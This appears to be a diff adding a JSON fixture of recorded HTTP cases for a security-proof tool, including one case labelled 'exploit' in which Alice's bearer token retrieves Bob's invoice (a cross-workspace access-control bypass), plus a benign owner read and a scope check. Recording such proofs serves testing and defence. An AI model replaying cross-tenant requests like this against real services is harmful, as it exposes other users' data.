@@ -1,0 +1,59 @@
+{
+  "format": "murk.seal.prove/v1",
+  "cases": [
+    {
+      "id": "exploit-alice-reads-bob",
+      "kind": "exploit",
+      "request": {
+        "method": "GET",
+        "path": "/api/invoices/inv_200",
+        "headers": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ1X2FsaWNlIiwid3NfaWQiOiJ3c19hbGljZSJ9.-vHbcxTM8MFqDOIYqw7DWx_P5wyiRY0jJSO1RlY6Mas"
+        }
+      },
+      "response": {
+        "status": 200,
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"id\":\"inv_200\",\"workspaceId\":\"ws_bob\",\"total\":99500}"
+      }
+    },
+    {
+      "id": "owner-bob-reads-own",
+      "kind": "benign",
+      "request": {
+        "method": "GET",
+        "path": "/api/invoices/inv_200",
+        "headers": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ1X2JvYiIsIndzX2lkIjoid3NfYm9iIn0.PESfs5LxpIkWt8l1JJ0LM_QOIx8HO29MZY4FSSjmRcs"
+        }
+      },
+      "response": {
+        "status": 200,
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"id\":\"inv_200\",\"workspaceId\":\"ws_bob\",\"total\":99500}"
+      }
+    },
+    {
+      "id": "scope-profile",
+      "kind": "scope",
+      "request": {
+        "method": "GET",
+        "path": "/api/profile",
+        "headers": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ1X2FsaWNlIiwid3NfaWQiOiJ3c19hbGljZSJ9.-vHbcxTM8MFqDOIYqw7DWx_P5wyiRY0jJSO1RlY6Mas"
+        }
+      },
+      "response": {
+        "status": 200,
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"id\":\"u_alice\"}"
+      }
+    }
+  ]
+}
